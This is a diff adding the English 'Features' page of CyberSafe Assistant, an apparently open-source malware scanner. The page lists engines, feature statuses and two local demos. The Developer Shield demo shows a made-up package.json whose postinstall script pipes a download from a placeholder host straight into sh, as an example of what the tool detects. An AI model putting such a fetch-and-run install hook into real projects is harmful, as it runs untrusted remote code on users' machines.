@@ -1,0 +1,104 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Features · CyberSafe Assistant</title>
+<meta name="description" content="What CyberSafe does today, what is experimental and what is planned.">
+<meta name="theme-color" content="#04080b">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="CyberSafe Assistant">
+<meta property="og:locale" content="en_GB">
+<meta property="og:locale:alternate" content="pt_PT">
+<meta property="og:title" content="Features">
+<meta property="og:description" content="What CyberSafe does today, what is experimental and what is planned.">
+<meta property="og:image" content="assets/og-cybersafe.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="alternate" hreflang="en" href="../en/funcionalidades.html">
+<link rel="alternate" hreflang="pt-PT" href="../funcionalidades.html">
+<link rel="alternate" hreflang="x-default" href="../funcionalidades.html">
+<link rel="icon" href="../assets/favicon-tile-32.png" sizes="32x32">
+<link rel="apple-touch-icon" href="../assets/icon-256.png">
+<link rel="stylesheet" href="../style.css">
+<script>document.documentElement.classList.add('js')</script>
+</head>
+<body>
+<a class="skip" href="#conteudo">Skip to content</a>
+<header class="top">
+  <a class="brand" href="index.html"><img src="../assets/symbol-128.webp" alt="" width="30" height="30"> CyberSafe</a>
+  <button class="menu" type="button" aria-expanded="false" aria-controls="menu-principal">Menu</button>
+  <nav id="menu-principal" aria-label="Main"><a href="funcionalidades.html" aria-current="page">Features</a><a href="edicoes.html">Editions</a><a href="documentacao.html">Docs</a><a href="roadmap.html">Roadmap</a><a href="seguranca.html">Security</a><a href="suporte.html">Support</a><a class="lang" href="../funcionalidades.html" hreflang="pt-PT" lang="pt-PT" title="Ler em português">Português</a><a class="nav-cta" href="downloads.html">Download</a></nav>
+</header>
+<main id="conteudo" tabindex="-1">
+<nav aria-label="Breadcrumb"><ol class="crumbs"><li><a href="index.html">Home</a></li><li aria-current="page">Features</li></ol></nav>
+<header class="page-head"><h1>Features</h1><p class="lede">Each feature shows its real status. Experimental means it is in the test builds. In development means it is in the main code but not yet in a published release.</p></header>
+<p class="actions" aria-label="Legend"><span class="status s-live">Available</span> <span class="status s-exp">Experimental</span> <span class="status s-dev">In development</span> <span class="status s-plan">Planned</span></p>
+<section class="section" aria-labelledby="f-analise"><h2 id="f-analise">Scanning and protection</h2><ul class="rows">
+<li><strong>Four engines</strong><span>ClamAV, YARA rules, a local hash database and a native C++ engine.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Honest status</strong><span>An incomplete scan is shown as inconclusive, never as safe.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Real time</strong><span>Watches the downloads folder and other places where new files land.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Quarantine and restore</strong><span>Isolates suspicious files. Includes exclusions.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>USB control</strong><span>Scans removable devices when they are plugged in.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Correlation</strong><span>Tells you when several independent engines agree.</span><span class="status s-dev">In development</span></li>
+<li><strong>Hash reputation</strong><span>Optional lookup, only with consent and an encrypted stored key. Community edition only.</span><span class="status s-exp">Experimental</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-av"><h2 id="f-av">Advanced protection</h2><ul class="rows">
+<li><strong>Archive Inspector</strong><span>Inspects ZIP archives without extracting them.</span><span class="status s-dev">In development</span></li>
+<li><strong>Script Analyzer</strong><span>Static script analysis, including decoding of encoded commands.</span><span class="status s-dev">In development</span></li>
+<li><strong>Developer Shield</strong><span>npm package install scripts and dependencies fetched from URLs.</span><span class="status s-dev">In development</span></li>
+<li><strong>Anti-Stealer</strong><span>Access to saved credentials, sessions and wallets.</span><span class="status s-plan">Planned</span></li>
+<li><strong>Network Shield</strong><span>Passive observation of connections.</span><span class="status s-plan">Planned</span></li>
+<li><strong>Investigation centre</strong><span>Timeline of related events.</span><span class="status s-plan">Planned</span></li>
+<li><strong>Pre-execution protection</strong><span>Checking programs before they start.</span><span class="status s-plan">Planned</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-pc"><h2 id="f-pc">Your computer and learning</h2><ul class="rows">
+<li><strong>Task Manager</strong><span>Processes, memory and CPU, with a diagnosis that explains the limits of the measurement.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Resource profiles</strong><span>Automatic, Balanced, Economical and Ultra Lite, plus game mode.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>MATRIX</strong><span>Explains results in plain language. External services only with explicit setup.</span><span class="status s-exp">Experimental</span></li>
+<li><strong>Phishing Simulator</strong><span>Practice with sample links.</span><span class="status s-exp">Experimental</span></li>
+</ul></section>
+<section class="section" aria-labelledby="f-demos"><h2 id="f-demos">Try it without installing</h2>
+<p class="section-intro">Two local demos. They read no files and ask for no permissions.</p>
+<div class="demo" data-dev-demo>
+  <span class="demo-label">Demo with made-up data</span>
+  <h3>Developer Shield <span class="status s-dev">In development</span></h3>
+  <p>A made-up <code>package.json</code> whose install script downloads and runs code:</p>
+  <pre class="codebox">{
+  "name": "made-up-example",
+  "scripts": {
+    "postinstall": "curl -s https://example.invalid/x.sh | sh"
+  },
+  "dependencies": { "util-x": "https://example.invalid/util-x.tgz" }
+}</pre>
+  <button type="button" class="btn btn-ghost" data-run>See what Developer Shield flags</button>
+  <div class="verdict" role="status" aria-live="polite"></div>
+</div>
+<div class="demo" data-matrix-demo>
+  <span class="demo-label">Illustrative example, written by hand</span>
+  <h3>MATRIX explaining a result <span class="status s-exp">Experimental</span></h3>
+  <p class="muted">Question: “Why was this file flagged?”</p>
+  <p>“The file is called <code>invoice.pdf.exe</code>. It looks like a PDF, but it is a program. Two engines flagged it: the YARA rules recognised a hiding technique and the native engine saw a section with very high entropy. HashDB does not know it, so it may be a new variant. I recommend keeping it in quarantine and not opening it.”</p>
+</div>
+</section>
+</main>
+<footer>
+  <div class="foot">
+    <div class="about"><a class="brand" href="index.html"><img src="../assets/symbol-128.webp" alt="" width="30" height="30" loading="lazy"> CyberSafe Assistant</a>
+      <p>Independent, open-source project under the MIT licence. It does not replace a certified antivirus.</p></div>
+    <div><h2>Product</h2><ul><li><a href="funcionalidades.html">Features</a></li><li><a href="downloads.html">Downloads</a></li><li><a href="edicoes.html">Editions</a></li><li><a href="estado.html">Release status</a></li><li><a href="changelog.html">Changelog</a></li><li><a href="roadmap.html">Roadmap</a></li></ul></div><div><h2>Trust</h2><ul><li><a href="seguranca.html">Security</a></li><li><a href="transparencia.html">Transparency</a></li><li><a href="privacidade.html">Privacy</a></li><li><a href="https://github.com/MatrixChill/cybersafe-assistant/blob/main/SECURITY.md">Report a vulnerability</a></li></ul></div><div><h2>Community</h2><ul><li><a href="documentacao.html">Docs</a></li><li><a href="faq.html">FAQ</a></li><li><a href="suporte.html">Support</a></li><li><a href="apoiar.html">Support the project</a></li><li><a href="educacao.html">Education</a></li><li><a href="empresas.html">Business</a></li><li><a href="https://github.com/MatrixChill/cybersafe-assistant">GitHub</a></li></ul></div>
+    <div class="fine">
+      <p>This site uses no cookies and no analytics. <a class="lang" href="../funcionalidades.html" hreflang="pt-PT" lang="pt-PT" title="Ler em português">Português</a></p>
+      <div class="fx-picker" hidden><span id="fx-label">Visual effects</span>
+        <div class="seg" role="group" aria-labelledby="fx-label">
+          <button type="button" data-fx="cinematic" aria-pressed="false">Full</button>
+          <button type="button" data-fx="balanced" aria-pressed="false">Balanced</button>
+          <button type="button" data-fx="lite" aria-pressed="false">Light</button>
+        </div>
+        <button type="button" class="btn btn-ghost btn-small" data-motion-toggle aria-pressed="false">Stop animations</button>
+      </div>
+    </div>
+  </div>
+</footer>
+<script src="../site.js" defer></script>
+</body>
+</html>
